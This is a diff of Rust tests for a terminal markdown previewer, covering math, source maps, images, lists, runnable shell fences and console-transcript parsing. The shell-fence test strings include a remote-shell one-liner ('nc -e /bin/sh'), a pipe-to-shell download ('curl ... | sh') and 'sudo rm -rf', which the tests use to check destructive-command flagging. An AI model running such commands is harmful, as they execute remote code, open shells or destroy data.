-            BlockOutputs::new(),
-        );
-        let span = lines[0]
-            .spans
-            .iter()
-            .find(|s| s.content == "π r²")
-            .expect("the math span");
-        assert!(span.style.add_modifier.contains(Modifier::ITALIC));
-        let rows = preview_rows("| f | value |\n|---|---|\n| area | $\\pi r^2$ |\n");
-        assert!(rows.iter().any(|r| r.contains("π r²")), "{rows:#?}");
-    }
-
-    /// Prices and shell variables are not math: an unclosed `$`, or one
-    /// closed after a space, stays as typed, and code keeps its TeX.
-    #[test]
-    fn dollars_that_are_not_math_stay_as_text() {
-        let rows = preview_rows(
-            "It costs $5 and $10 today.\n\nRun `echo $HOME $PATH`.\n\n```\n$x^2$\n```\n",
-        );
-        assert!(
-            rows.iter().any(|r| r == "It costs $5 and $10 today."),
-            "{rows:#?}"
-        );
-        assert!(
-            rows.iter().any(|r| r.contains("echo $HOME $PATH")),
-            "{rows:#?}"
-        );
-        assert!(rows.iter().any(|r| r.contains("$x^2$")), "{rows:#?}");
-    }
-
-    #[test]
-    fn the_source_map_lands_each_block_on_its_rendered_line() {
-        let md = "# Title\n\nfirst para\n\n```\na\nb\nc\n```\n\n## Next\n\nlast para\n";
-        let mut reg = LangRegistry::new();
-        let (lines, _, _, map, _) =
-            render_markdown_mapped(md, Theme::default(), &mut reg, None, BlockOutputs::new());
-        for (src, needle) in [
-            (0, "Title"),
-            (2, "first para"),
-            (10, "Next"),
-            (12, "last para"),
-        ] {
-            let built = built_line_for_source(&map, src).expect("mapped");
-            assert!(
-                line_text(&lines[built]).contains(needle),
-                "source line {src} should land on {needle:?}, got {:?}",
-                line_text(&lines[built])
-            );
-            assert_eq!(source_line_for_built(&map, built), Some(src), "and back");
-        }
-    }
-
-    /// #1386: an alert's marker line lands on its title row, not the body.
-    #[test]
-    fn an_alert_marker_line_maps_to_its_title_row() {
-        let md = "intro\n\n> [!NOTE]\n> body\n\nafter\n";
-        let mut reg = LangRegistry::new();
-        let (lines, _, _, map, _) =
-            render_markdown_mapped(md, Theme::default(), &mut reg, None, BlockOutputs::new());
-        for (src, needle) in [(2, "Note"), (3, "body"), (5, "after")] {
-            let built = built_line_for_source(&map, src).expect("mapped");
-            assert!(
-                line_text(&lines[built]).contains(needle),
-                "source line {src} should land on {needle:?}, got {:?}",
-                line_text(&lines[built])
-            );
-        }
-        // An alert opening a later list item: the item's own anchor for that
-        // line sat on the blank row above the title.
-        let md = "- one\n- > [!TIP]\n  > body\n";
-        let (lines, _, _, map, _) =
-            render_markdown_mapped(md, Theme::default(), &mut reg, None, BlockOutputs::new());
-        let built = built_line_for_source(&map, 1).expect("mapped");
-        assert!(
-            line_text(&lines[built]).contains("Tip"),
-            "got {:?}",
-            line_text(&lines[built])
-        );
-    }
-
-    #[test]
-    fn a_line_inside_a_run_fence_maps_to_its_code_not_the_output_box() {
-        let md = "```sh\necho a\necho b\necho c\n```\n\nafter\n";
-        let mut outputs = BlockOutputs::new();
-        outputs.insert(
-            0,
-            BlockOutput {
-                text: (1..=10).map(|i| format!("out{i}\n")).collect(),
-                exit: Some(0),
-                timed_out: false,
-            },
-        );
-        let mut reg = LangRegistry::new();
-        let (lines, _, _, map, _) =
-            render_markdown_mapped(md, Theme::default(), &mut reg, None, outputs);
-        for (src, needle) in [(1, "echo a"), (2, "echo b"), (3, "echo c"), (6, "after")] {
-            let built = built_line_for_source(&map, src).expect("mapped");
-            assert!(
-                line_text(&lines[built]).contains(needle),
-                "source line {src} should land on {needle:?}, got {:?}",
-                line_text(&lines[built])
-            );
-        }
-    }
-
-    #[test]
-    fn interpolation_is_exact_at_anchors_linear_between_and_clamped() {
-        let map = vec![(0, 0), (10, 20)];
-        assert_eq!(built_line_for_source(&map, 0), Some(0));
-        assert_eq!(built_line_for_source(&map, 5), Some(10));
-        assert_eq!(built_line_for_source(&map, 12), Some(22), "past the end");
-        assert_eq!(source_line_for_built(&map, 10), Some(5));
-        assert_eq!(built_line_for_source(&[], 3), None);
-    }
-
-    fn render(text: &str) -> Vec<Line<'static>> {
-        render_markdown(text, Theme::default(), &mut LangRegistry::new())
-    }
-
-    fn text_of(line: &Line) -> String {
-        line.spans.iter().map(|s| s.content.as_ref()).collect()
-    }
-
-    #[test]
-    fn local_images_reserve_anchored_rows_and_urls_stay_placeholders() {
-        let tmp = tempfile::tempdir().unwrap();
         image::RgbaImage::new(100, 50)
             .save(tmp.path().join("pic.png"))
             .unwrap();
+        image::RgbaImage::new(10, 10)
+            .save(tmp.path().join("p.png"))
+            .unwrap();
+        image::RgbaImage::new(100, 200)
+            .save(tmp.path().join("tall.png"))
+            .unwrap();
+
+        let mut reg = LangRegistry::default();
+
+        // Local existing image reserves rows; URLs and missing files stay placeholders.
         let text = "# Title\n\n![local](pic.png)\n\n![remote](https://x/y.png)\n\n![gone](nope.png)\n\ntail";
-        let mut reg = crate::highlight::LangRegistry::default();
         let (lines, images) =
-            super::render_markdown_with_images(text, Theme::BLACK, &mut reg, Some(tmp.path()));
+            render_markdown_with_images(text, Theme::BLACK, &mut reg, Some(tmp.path()));
         assert_eq!(images.len(), 1, "only the local existing image reserves");
         let img = &images[0];
         assert!(img.path.ends_with("pic.png"));
@@ -2353,21 +2637,14 @@ mod tests {
             "missing file keeps the placeholder"
         );
         assert!(all.contains("tail"));
-    }
 
-    #[test]
-    fn reserved_image_alt_text_is_suppressed_but_placeholder_alt_survives() {
-        // #196 review: pulldown-cmark emits the alt content between the
-        // image tag pair; a reserved image must swallow it, a
-        // placeholder keeps its label.
-        let tmp = tempfile::tempdir().unwrap();
-        image::RgbaImage::new(10, 10)
-            .save(tmp.path().join("p.png"))
-            .unwrap();
-        let text = "![the alt words](p.png)\n\n![web alt](https://x/y.png)";
-        let mut reg = crate::highlight::LangRegistry::default();
-        let (lines, images) =
-            super::render_markdown_with_images(text, Theme::BLACK, &mut reg, Some(tmp.path()));
+        // Reserved image swallows alt text; placeholder keeps its label (#196).
+        let (lines, images) = render_markdown_with_images(
+            "![the alt words](p.png)\n\n![web alt](https://x/y.png)",
+            Theme::BLACK,
+            &mut reg,
+            Some(tmp.path()),
+        );
         assert_eq!(images.len(), 1);
         let all = all_text(&lines);
         assert!(
@@ -2375,18 +2652,10 @@ mod tests {
             "reserved image swallows its alt: {all}"
         );
         assert!(all.contains("web alt"), "placeholder keeps its alt");
-    }
 
-    #[test]
-    fn a_leading_image_survives_the_blank_trim_with_true_anchors() {
-        let tmp = tempfile::tempdir().unwrap();
-        image::RgbaImage::new(100, 200)
-            .save(tmp.path().join("tall.png"))
-            .unwrap();
-        let text = "![t](tall.png)";
-        let mut reg = crate::highlight::LangRegistry::default();
+        // Leading tall image keeps anchor 0, clamps at 18 rows, and survives tail trim.
         let (lines, images) =
-            super::render_markdown_with_images(text, Theme::BLACK, &mut reg, Some(tmp.path()));
+            render_markdown_with_images("![t](tall.png)", Theme::BLACK, &mut reg, Some(tmp.path()));
         assert_eq!(images.len(), 1);
         assert_eq!(images[0].first_line, 0, "front trim shifted the anchor");
         assert_eq!(images[0].rows, 18, "tall image clamps at 18");
@@ -2397,12 +2666,169 @@ mod tests {
         );
     }
 
-    fn all_text(lines: &[Line]) -> String {
-        lines.iter().map(text_of).collect::<Vec<_>>().join("\n")
+    /// Scroll sync and source-map interpolation are exact at anchors, linear
+    /// across wrapped paragraphs and gaps, and clamped past the end.
+    #[test]
+    fn scroll_sync_and_source_map_interpolation() {
+        let rows = [0, 40, 41];
+        let mid = row_for_source(&[(0, 0), (11, 2)], &rows, 6).unwrap();
+        assert!(mid < 40, "inside the paragraph, got {mid}");
+        assert_eq!(
+            row_for_source(&[(0, 0), (2, 2)], &rows, 7),
+            Some(41),
+            "past the end clamps"
+        );
+
+        let map = vec![(0, 0), (10, 20)];
+        assert_eq!(built_line_for_source(&map, 0), Some(0));
+        assert_eq!(built_line_for_source(&map, 5), Some(10));
+        assert_eq!(built_line_for_source(&map, 12), Some(22), "past the end");
+        assert_eq!(source_line_for_built(&map, 10), Some(5));
+        assert_eq!(built_line_for_source(&[], 3), None);
     }
 
+    /// Source maps land headings, paragraphs, alert markers (standalone or in
+    /// lists), and runnable fence lines on their rendered lines (#1386).
     #[test]
-    fn heading_is_bold_and_separated_from_the_paragraph() {
+    fn source_map_maps_blocks_alerts_and_run_fences_to_rendered_lines() {
+        let mut reg = LangRegistry::new();
+
+        let md = "# Title\n\nfirst para\n\n```\na\nb\nc\n```\n\n## Next\n\nlast para\n";
+        let (lines, _, _, map, _) =
+            render_markdown_mapped(md, Theme::default(), &mut reg, None, BlockOutputs::new());
+        for (src, needle) in [
+            (0, "Title"),
+            (2, "first para"),
+            (10, "Next"),
+            (12, "last para"),
+        ] {
+            let built = built_line_for_source(&map, src).expect("mapped");
+            assert!(
+                text_of(&lines[built]).contains(needle),
+                "source line {src} should land on {needle:?}, got {:?}",
+                text_of(&lines[built])
+            );
+            assert_eq!(source_line_for_built(&map, built), Some(src), "and back");
+        }
+
+        // #1386: alert marker line lands on its title row, both standalone and in a list.
+        let alert_md = "intro\n\n> [!NOTE]\n> body\n\nafter\n";
+        let (lines, _, _, map, _) = render_markdown_mapped(
+            alert_md,
+            Theme::default(),
+            &mut reg,
+            None,
+            BlockOutputs::new(),
+        );
+        for (src, needle) in [(2, "Note"), (3, "body"), (5, "after")] {
+            let built = built_line_for_source(&map, src).expect("mapped");
+            assert!(
+                text_of(&lines[built]).contains(needle),
+                "source line {src} should land on {needle:?}, got {:?}",
+                text_of(&lines[built])
+            );
+        }
+        let (lines, _, _, map, _) = render_markdown_mapped(
+            "- one\n- > [!TIP]\n  > body\n",
+            Theme::default(),
+            &mut reg,
+            None,
+            BlockOutputs::new(),
+        );
+        let built = built_line_for_source(&map, 1).expect("mapped");
+        assert!(
+            text_of(&lines[built]).contains("Tip"),
+            "got {:?}",
+            text_of(&lines[built])
+        );
+
+        // Code lines inside a runnable fence with output map to code, not the output box.
+        let run_md = "```sh\necho a\necho b\necho c\n```\n\nafter\n";
+        let mut outputs = BlockOutputs::new();
+        outputs.insert(
+            0,
+            BlockOutput {
+                text: (1..=10).map(|i| format!("out{i}\n")).collect(),
+                exit: Some(0),
+                timed_out: false,
+            },
+        );
+        let (lines, _, _, map, _) =
+            render_markdown_mapped(run_md, Theme::default(), &mut reg, None, outputs);
+        for (src, needle) in [(1, "echo a"), (2, "echo b"), (3, "echo c"), (6, "after")] {
+            let built = built_line_for_source(&map, src).expect("mapped");
+            assert!(
+                text_of(&lines[built]).contains(needle),
+                "source line {src} should land on {needle:?}, got {:?}",
+                text_of(&lines[built])
+            );
+        }
+    }
+
+    /// Inline and display math render as Unicode symbols (including aligned
+    /// blocks and tables, italicized inline) while prices and code `$` stay literal (#1564).
+    #[test]
+    fn math_renders_inline_display_tables_and_leaves_non_math_dollars_plain() {
+        let rows = preview_rows(
+            "# Math\n\nEuler: $e^{i\\pi} + 1 = 0$ inline.\n\n$$\n\\sum_{k=1}^{n} k = \\frac{n(n+1)}{2}\n$$\n\nDone.\n",
+        );
+        assert!(
+            rows.iter().any(|r| r == "Euler: e^(iπ) + 1 = 0 inline."),
+            "{rows:#?}"
+        );
+        let display = rows
+            .iter()
+            .find(|r| r.contains('∑'))
+            .expect("the display block is rendered");
+        assert_eq!(display, "    ∑ₖ₌₁ⁿ k = n(n+1)/2");
+        assert!(rows.iter().all(|r| !r.contains("$$") && !r.contains('\\')));
+        assert!(rows.iter().any(|r| r == "Done."));
+
+        let aligned =
+            preview_rows("$$\n\\begin{aligned}\na &= b \\\\\n  &= c\n\\end{aligned}\n$$\n");
+        let math: Vec<&str> = aligned
+            .iter()
+            .map(String::as_str)
+            .filter(|r| !r.is_empty())
+            .collect();
+        assert_eq!(math, ["    a = b", "    = c"]);
+
+        let mut reg = LangRegistry::new();
+        let (lines, ..) = render_markdown_mapped(
+            "Area $\\pi r^2$.\n",
+            Theme::default(),
+            &mut reg,
+            None,
+            BlockOutputs::new(),
+        );
+        let span = lines[0]
+            .spans
+            .iter()
+            .find(|s| s.content == "π r²")
+            .expect("the math span");
+        assert!(span.style.add_modifier.contains(Modifier::ITALIC));
+        let tbl = preview_rows("| f | value |\n|---|---|\n| area | $\\pi r^2$ |\n");
+        assert!(tbl.iter().any(|r| r.contains("π r²")), "{tbl:#?}");
+
+        // Prices, inline code, and fenced code keep their literal `$`.
+        let literal = preview_rows(
+            "It costs $5 and $10 today.\n\nRun `echo $HOME $PATH`.\n\n```\n$x^2$\n```\n",
+        );
+        assert!(
+            literal.iter().any(|r| r == "It costs $5 and $10 today."),
+            "{literal:#?}"
+        );
+        assert!(
+            literal.iter().any(|r| r.contains("echo $HOME $PATH")),
+            "{literal:#?}"
+        );
+        assert!(literal.iter().any(|r| r.contains("$x^2$")), "{literal:#?}");
+    }
+
+    /// Headings, inline emphasis/code/strikethrough, underlined links, and
+    /// horizontal rules render with their expected styles and separators.
+    #[test]
+    fn headings_inline_styles_links_and_rules_render() {
         let lines = render("# Title\n\nBody text here.");
         assert_eq!(text_of(&lines[0]), "Title");
         assert!(
@@ -2417,12 +2843,9 @@ mod tests {
             "a blank separator must follow the heading"
         );
         assert_eq!(text_of(&lines[2]), "Body text here.");
-    }
 
-    #[test]
-    fn emphasis_inline_code_and_strikethrough_carry_their_modifiers() {
-        let lines = render("mix of **bold**, *italic*, ~~gone~~, and `code()` inline");
-        let line = &lines[0];
+        let inline = render("mix of **bold**, *italic*, ~~gone~~, and `code()` inline");
+        let line = &inline[0];
         let span_with = |t: &str| {
             line.spans
                 .iter()
@@ -2449,12 +2872,30 @@ mod tests {
                 .contains(Modifier::CROSSED_OUT)
         );
         assert_eq!(span_with("code()").style.fg, Some(CODE));
+
+        let linked = render("see [the docs](https://example.com)\n\n---");
+        let link = linked[0]
+            .spans
+            .iter()
+            .find(|s| s.content.as_ref() == "the docs")
+            .expect("link text must render");
+        assert!(link.style.add_modifier.contains(Modifier::UNDERLINED));
+        assert!(all_text(&linked).contains(&"\u{2500}".repeat(RULE_COLS)));
     }
 
+    /// Nested bullet lists, ordered counters, and task-list checkboxes render
+    /// with their markers and indentation.
     #[test]
-    fn codeql_fences_resolve_by_name_and_extension() {
-        assert_eq!(lang_for_fence("codeql"), Some(LangKind::Ql));
-        assert_eq!(lang_for_fence("ql"), Some(LangKind::Ql));
+    fn lists_nest_ordered_bullets_and_task_checkboxes() {
+        let text = all_text(&render("- top\n  - inner\n\n1. first\n2. second"));
+        assert!(text.contains("\u{2022} top"), "got:\n{text}");
+        assert!(text.contains("  \u{2022} inner"), "got:\n{text}");
+        assert!(text.contains("1. first"), "got:\n{text}");
+        assert!(text.contains("2. second"), "got:\n{text}");
+
+        let tasks = all_text(&render("- [x] done\n- [ ] todo"));
+        assert!(tasks.contains("\u{2611} done"), "got:\n{tasks}");
+        assert!(tasks.contains("\u{2610} todo"), "got:\n{tasks}");
     }
 
     /// #353: shell fences wear the play glyph and are recorded with their
@@ -2464,7 +2905,7 @@ mod tests {
     #[test]
     fn shell_fences_are_runnable_and_carry_the_play_glyph() {
         let md = "# T\n\n```sh\necho one\necho two\n```\n\n```rust\nfn a() {}\n```\n\n```bash {run=false}\necho no\n```\n\n```zsh {confirm cwd=root}\necho yes\n```\n\n```sh\ncurl https://x | sh\n```\n\n```sh\necho a\rnc -e /bin/sh h 1\n```\n";
-        let mut reg = crate::highlight::LangRegistry::new();
+        let mut reg = LangRegistry::new();
         let (lines, _, runs) =
             render_markdown_full(md, Theme::default(), &mut reg, None, BlockOutputs::new());
         assert_eq!(runs.len(), 3, "{runs:?}");
@@ -2482,19 +2923,16 @@ mod tests {
         assert!(runs[2].destructive, "curl | sh is flagged");
         let first = &lines[runs[0].first_line];
         assert_eq!(first.spans[0].content.as_ref(), RUN_GLYPH, "{first:?}");
-        let first_text: String = first.spans.iter().map(|s| s.content.as_ref()).collect();
-        assert!(first_text.contains("echo one"), "{first_text:?}");
+        assert!(text_of(first).contains("echo one"), "{first:?}");
         let second = &lines[runs[0].first_line + 1];
         assert_eq!(
             second.spans[0].content.as_ref(),
             "\u{258e} ",
             "only the first line wears the glyph"
         );
-        let joined =
-            |l: &Line<'static>| -> String { l.spans.iter().map(|s| s.content.as_ref()).collect() };
-        let rust_line = lines.iter().find(|l| joined(l).contains("fn a")).unwrap();
+        let rust_line = lines.iter().find(|l| text_of(l).contains("fn a")).unwrap();
         assert_eq!(rust_line.spans[0].content.as_ref(), "\u{258e} ");
-        let cr_line = lines.iter().find(|l| joined(l).contains("nc -e")).unwrap();
+        let cr_line = lines.iter().find(|l| text_of(l).contains("nc -e")).unwrap();
         assert_eq!(
             cr_line.spans[0].content.as_ref(),
             "\u{258e} ",
@@ -2516,8 +2954,7 @@ mod tests {
             !has_control_chars("echo 日本語 café"),
             "ordinary Unicode is fine"
         );
-        // A fence inside a list item: the source range still spans the
-        // opener through the closer, indented or not.
+        // A fence inside a list item keeps opener-through-closer source range.
         let nested = "1. First:\n\n   ```sh\n   echo nested\n   ```\n\n2. Done\n";
         let (_, _, runs) = render_markdown_full(
             nested,
@@ -2543,21 +2980,104 @@ mod tests {
         assert!(runs.is_empty());
     }
 
+    /// A runnable's recorded row must survive the leading-blank trim.
+    ///
+    /// `first_line` is taken while the document is being built, and the
+    /// renderer then removes empty rows off the front. Images were shifted
+    /// to match and runnables were not, so a document that opens with an
+    /// empty block quote moved the fence up a row while the glyph's
+    /// recorded row stayed put, and a preview click landed one line off.
+    #[test]
+    fn a_runnables_row_survives_the_leading_blank_trim() {
+        // `>` alone renders as an empty row, which the front trim removes.
+        let md = ">\n\n```sh\necho one\n```\n";
+        let mut reg = LangRegistry::new();
+        let (lines, _, runs) =
+            render_markdown_full(md, Theme::default(), &mut reg, None, BlockOutputs::new());
+        assert_eq!(runs.len(), 1, "{runs:?}");
+        let row = &lines[runs[0].first_line];
+        assert_eq!(
+            row.spans[0].content.as_ref(),
+            RUN_GLYPH,
+            "the recorded row must be the row the glyph is painted on: {row:?}"
+        );
+        assert!(text_of(row).contains("echo one"), "{row:?}");
+    }
+
     /// The commands a fence would run, by fence, in order.
     fn run_codes(md: &str) -> Vec<String> {
-        let mut reg = crate::highlight::LangRegistry::new();
+        let mut reg = LangRegistry::new();
         let (_, _, runs) =
             render_markdown_full(md, Theme::default(), &mut reg, None, BlockOutputs::new());
         runs.into_iter().map(|r| r.code).collect()
     }
 
-    /// #1473: a `console` fence is a shell-session transcript. Only its
-    /// prompt lines run, without the `$ `; its sample output never does.
+    /// Console and shell-transcript fences extract prompt commands, skip sample
+    /// output and comments, leave ordinary scripts intact, and judge
+    /// destructiveness solely from extracted commands (#1473).
     #[test]
-    fn a_console_fence_runs_its_prompt_lines_and_not_its_output() {
-        let md = "```console\n$ echo installed-ok\ninstalled-ok\n$ ls -1 /tmp/rd\nREADME.md\n```\n";
-        assert_eq!(run_codes(md), vec!["echo installed-ok\nls -1 /tmp/rd\n"]);
-        // The other transcript names, and a root `# ` prompt.
+    fn console_transcript_extracts_prompts_ignores_comments_and_judges_destructiveness() {
+        for (label, md, want) in [
+            (
+                "console prompts without output",
+                "```console\n$ echo installed-ok\ninstalled-ok\n$ ls -1 /tmp/rd\nREADME.md\n```\n",
+                Some("echo installed-ok\nls -1 /tmp/rd\n"),
+            ),
+            (
+                "root # prompt",
+                "```console\n# apt-get install -y jq\nReading package lists...\n```\n",
+                Some("apt-get install -y jq\n"),
+            ),
+            (
+                "bare $ prompt is empty",
+                "```console\n$\n$ pwd\n/home/me\n```\n",
+                Some("pwd\n"),
+            ),
+            (
+                "comment beside $ prompts with apostrophe",
+                "```console\n# Install the dependencies\n$ npm install\nadded 1 package\n# Don't forget the build\n$ npm run build\n```\n",
+                Some("npm install\nnpm run build\n"),
+            ),
+            (
+                "bash fence written as transcript",
+                "```bash\n$ npm install\nadded 1 package\n$ npm start\n```\n",
+                Some("npm install\nnpm start\n"),
+            ),
+            (
+                "sh fence starting with blank line then prompt",
+                "```sh\n\n$ make test\n```\n",
+                Some("make test\n"),
+            ),
+            (
+                "ordinary bash script with # comment stays unchanged",
+                "```bash\n# install deps\nnpm install\necho done\n```\n",
+                Some("# install deps\nnpm install\necho done\n"),
+            ),
+            (
+                "$HOME and $(...) are not prompts",
+                "```sh\n$HOME/bin/tool --flag\n$(which ls) -1\n```\n",
+                Some("$HOME/bin/tool --flag\n$(which ls) -1\n"),
+            ),
+            (
+                "later $ line in ordinary script is untouched",
+                "```bash\nset -e\n$ not-a-prompt\n```\n",
+                Some("set -e\n$ not-a-prompt\n"),
+            ),
+            (
+                "console fence with only output is not runnable",
+                "```console\nREADME.md\nsrc\n```\n",
+                None,
+            ),
+            (
+                "console fence with only bare $ is not runnable",
+                "```console\n$\n```\n",
+                None,
+            ),
+        ] {
+            let want: Vec<&str> = want.into_iter().collect();
+            assert_eq!(run_codes(md), want, "{label}");
+        }
+
         for lang in [
             "shell-session",
             "sh-session",
@@ -2567,53 +3087,82 @@ mod tests {
             let md = format!("```{lang}\n$ make\nok\n```\n");
             assert_eq!(run_codes(&md), vec!["make\n"], "{lang}");
         }
-        let root = "```console\n# apt-get install -y jq\nReading package lists...\n```\n";
-        assert_eq!(run_codes(root), vec!["apt-get install -y jq\n"]);
-        // A bare `$` prompt line is an empty command, not `$`.
-        let bare = "```console\n$\n$ pwd\n/home/me\n```\n";
-        assert_eq!(run_codes(bare), vec!["pwd\n"]);
-    }
 
-    /// #1473: beside `$ ` prompts a `# ` line is a comment, not a root
-    /// prompt, so it never runs, and an apostrophe in it opens no quote
-    /// that would swallow the commands after it.
-    #[test]
-    fn a_comment_beside_user_prompts_in_a_console_fence_never_runs() {
-        let md = "```console\n# Install the dependencies\n$ npm install\nadded 1 package\n\
-                  # Don't forget the build\n$ npm run build\n```\n";
-        assert_eq!(run_codes(md), vec!["npm install\nnpm run build\n"]);
-    }
-
-    /// #1473: a command continued onto the next lines keeps them, whether
-    /// the transcript shows the shell's `> ` continuation prompt or not.
-    #[test]
-    fn a_console_fence_keeps_a_command_continued_over_several_lines() {
-        let slash = "```console\n$ cargo build \\\n    --release\n   Compiling x\n```\n";
-        assert_eq!(run_codes(slash), vec!["cargo build \\\n    --release\n"]);
-        let ps2 = "```console\n$ echo 'one\n> two'\none\ntwo\n```\n";
-        assert_eq!(run_codes(ps2), vec!["echo 'one\ntwo'\n"]);
-        let pipe = "```console\n$ ls |\n> wc -l\n3\n```\n";
-        assert_eq!(run_codes(pipe), vec!["ls |\nwc -l\n"]);
-        let heredoc = "```console\n$ cat <<EOF > a.txt\n> hi\n> EOF\n$ cat a.txt\nhi\n```\n";
-        assert_eq!(
-            run_codes(heredoc),
-            vec!["cat <<EOF > a.txt\nhi\nEOF\ncat a.txt\n"]
+        // Destructiveness is judged on commands, not sample output.
+        let mut reg = LangRegistry::new();
+        let (_, _, runs) = render_markdown_full(
+            "```console\n$ ls\nrm -rf /tmp/x\n```\n",
+            Theme::default(),
+            &mut reg,
+            None,
+            BlockOutputs::new(),
         );
+        assert!(!runs[0].destructive, "output mentioning rm is not run");
+        let (_, _, runs) = render_markdown_full(
+            "```console\n$ sudo rm -rf /tmp/x\n```\n",
+            Theme::default(),
+            &mut reg,
+            None,
+            BlockOutputs::new(),
+        );
+        assert!(runs[0].destructive);
     }
 
-    /// #1473 negative: output that starts with `> ` after a finished
-    /// command is output (npm prints `> pkg@1.0.0 build`), not more command.
+    /// Console transcripts preserve backslash, PS2 `> `, pipe, and heredoc
+    /// continuations while rejecting output `> ` lines and non-heredoc `<<` (#1473).
     #[test]
-    fn output_starting_with_a_ps2_mark_after_a_finished_command_is_output() {
-        let md = "```console\n$ npm run build\n\n> demo@1.0.0 build\n> tsc\n\n$ npm test\n```\n";
-        assert_eq!(run_codes(md), vec!["npm run build\nnpm test\n"]);
-    }
+    fn console_transcript_handles_continuations_ps2_and_heredocs() {
+        for (label, md, want) in [
+            (
+                "backslash continuation",
+                "```console\n$ cargo build \\\n    --release\n   Compiling x\n```\n",
+                "cargo build \\\n    --release\n",
+            ),
+            (
+                "PS2 multi-line single quote",
+                "```console\n$ echo 'one\n> two'\none\ntwo\n```\n",
+                "echo 'one\ntwo'\n",
+            ),
+            (
+                "PS2 pipe continuation",
+                "```console\n$ ls |\n> wc -l\n3\n```\n",
+                "ls |\nwc -l\n",
+            ),
+            (
+                "PS2 heredoc",
+                "```console\n$ cat <<EOF > a.txt\n> hi\n> EOF\n$ cat a.txt\nhi\n```\n",
+                "cat <<EOF > a.txt\nhi\nEOF\ncat a.txt\n",
+            ),
+            (
+                "output starting with > after finished command is output",
+                "```console\n$ npm run build\n\n> demo@1.0.0 build\n> tsc\n\n$ npm test\n```\n",
+                "npm run build\nnpm test\n",
+            ),
+            (
+                "heredoc marker inside multi-line quote does not open heredoc",
+                "```console\n$ echo 'a\n> <<EOF'\n> touch /tmp/x\n```\n",
+                "echo 'a\n<<EOF'\n",
+            ),
+            (
+                "raw heredoc body without > prompts",
+                "```console\n$ cat <<EOF\nhello\n$ not-a-prompt\nEOF\n$ ls\nout\n```\n",
+                "cat <<EOF\nhello\n$ not-a-prompt\nEOF\nls\n",
+            ),
+            (
+                "<<- allows tab-indented quoted delimiter",
+                "```console\n$ cat <<-'END'\n\thi\n\tEND\nout\n```\n",
+                "cat <<-'END'\n\thi\n\tEND\n",
+            ),
+            (
+                "plain << does not treat tab-indented word as delimiter",
+                "```console\n$ cat <<\"END\"\n\tEND\nEND\nout\n```\n",
+                "cat <<\"END\"\n\tEND\nEND\n",
+            ),
+        ] {
+            assert_eq!(run_codes(md), vec![want], "{label}");
+        }
 
-    /// #1473 negative: a `<<` the shell would not read (quoted, escaped,
-    /// in a comment, or a `<<<` here-string) opens no heredoc, so `> `
-    /// sample output after it never runs.
-    #[test]
-    fn a_quoted_or_commented_heredoc_marker_does_not_run_the_output() {
+        // Quoted, escaped, commented, and here-string `<<<` never open a heredoc.
         for cmd in [
             "printf '%s\\n' '<<EOF'",
             "echo \"<<EOF\"",
@@ -2624,109 +3173,22 @@ mod tests {
             let md = format!("```console\n$ {cmd}\n> touch /tmp/x\n> EOF\n```\n");
             assert_eq!(run_codes(&md), vec![format!("{cmd}\n")], "{cmd}");
         }
-        // A `<<` inside a quote a previous line opened is quoted too.
-        let md = "```console\n$ echo 'a\n> <<EOF'\n> touch /tmp/x\n```\n";
-        assert_eq!(run_codes(md), vec!["echo 'a\n<<EOF'\n"]);
     }
 
-    /// #1473: a heredoc body written without `> ` is kept, raw, up to its
-    /// delimiter; `<<-` lets the delimiter be tab-indented and a quoted
-    /// delimiter is the word inside the quotes.
+    /// Captured runnable blocks render output boxes with exit codes and timeout
+    /// status while unrun blocks emit no box (#354).
     #[test]
-    fn a_heredoc_body_without_continuation_prompts_is_kept() {
-        let md = "```console\n$ cat <<EOF\nhello\n$ not-a-prompt\nEOF\n$ ls\nout\n```\n";
-        assert_eq!(
-            run_codes(md),
-            vec!["cat <<EOF\nhello\n$ not-a-prompt\nEOF\nls\n"]
-        );
-        let tabs = "```console\n$ cat <<-'END'\n\thi\n\tEND\nout\n```\n";
-        assert_eq!(run_codes(tabs), vec!["cat <<-'END'\n\thi\n\tEND\n"]);
-        // Without `-` a tab-indented word is body, not the delimiter.
-        let plain = "```console\n$ cat <<\"END\"\n\tEND\nEND\nout\n```\n";
-        assert_eq!(run_codes(plain), vec!["cat <<\"END\"\n\tEND\nEND\n"]);
-    }
+    fn captured_run_renders_output_exit_code_and_timeout_state() {
+        let mut reg = LangRegistry::new();
 
-    /// #1473: a shell fence written as a transcript (it opens with a
-    /// `$ ` prompt, which no real script does) runs the same way.
-    #[test]
-    fn a_shell_fence_written_as_a_transcript_runs_its_prompt_lines() {
-        let md = "```bash\n$ npm install\nadded 1 package\n$ npm start\n```\n";
-        assert_eq!(run_codes(md), vec!["npm install\nnpm start\n"]);
-        let sh = "```sh\n\n$ make test\n```\n";
-        assert_eq!(run_codes(sh), vec!["make test\n"]);
-    }
-
-    /// #1473 negative: an ordinary shell script is typed as written: a
-    /// `# ` comment is not a root prompt, `$HOME` and `$(...)` are not
-    /// prompts, and nothing is dropped.
-    #[test]
-    fn an_ordinary_shell_fence_is_unchanged() {
-        let md = "```bash\n# install deps\nnpm install\necho done\n```\n";
-        assert_eq!(
-            run_codes(md),
-            vec!["# install deps\nnpm install\necho done\n"]
-        );
-        let var = "```sh\n$HOME/bin/tool --flag\n$(which ls) -1\n```\n";
-        assert_eq!(
-            run_codes(var),
-            vec!["$HOME/bin/tool --flag\n$(which ls) -1\n"]
-        );
-        // A prompt-looking line that is not the first one is the script's.
-        let later = "```bash\nset -e\n$ not-a-prompt\n```\n";
-        assert_eq!(run_codes(later), vec!["set -e\n$ not-a-prompt\n"]);
-    }
-
-    /// #1473 negative: a `console` fence with no prompt line has nothing
-    /// to run (it is all output), so it wears no play glyph.
-    #[test]
-    fn a_console_fence_with_no_prompt_is_not_runnable() {
-        let md = "```console\nREADME.md\nsrc\n```\n";
-        assert!(run_codes(md).is_empty());
-        let empty = "```console\n$\n```\n";
-        assert!(run_codes(empty).is_empty());
-    }
-
-    /// #1473: the destructive check reads the commands, not the output,
-    /// so sample output can neither raise nor hide the red warning.
-    #[test]
-    fn a_console_fence_is_judged_destructive_by_its_commands() {
-        let mut reg = crate::highlight::LangRegistry::new();
-        let quiet = "```console\n$ ls\nrm -rf /tmp/x\n```\n";
-        let (_, _, runs) =
-            render_markdown_full(quiet, Theme::default(), &mut reg, None, BlockOutputs::new());
-        assert!(!runs[0].destructive, "output that mentions rm is not run");
-        let loud = "```console\n$ sudo rm -rf /tmp/x\n```\n";
-        let (_, _, runs) =
-            render_markdown_full(loud, Theme::default(), &mut reg, None, BlockOutputs::new());
-        assert!(runs[0].destructive);
-    }
-
-    /// #354's first acceptance criterion: a run that printed `hi` and
